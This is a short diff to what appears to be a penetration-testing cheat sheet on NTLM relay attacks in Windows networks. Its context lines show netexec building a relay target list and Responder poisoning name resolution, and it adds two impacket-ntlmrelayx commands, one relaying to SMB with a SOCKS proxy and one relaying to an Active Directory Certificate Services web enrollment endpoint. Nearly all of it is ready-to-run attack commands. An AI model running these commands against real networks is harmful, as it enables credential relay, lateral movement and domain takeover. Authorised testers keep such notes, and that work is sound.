@@ -18,6 +18,12 @@ netexec smb 192.168.1.0/24 --gen-relay-list targets.txt
 
 # start responder
 responder -I <interface> -wrf
+
+#SMB Relay
+impacket-ntlmrelayx -tf targets.txt -smb2support -socks -t smb://<ip>
+
+#ADCS Relay
+impacket-ntlmrelayx -tf targets.txt -t http://dc/certsrv/certfnsh.asp -smb2support
 ```
 
 
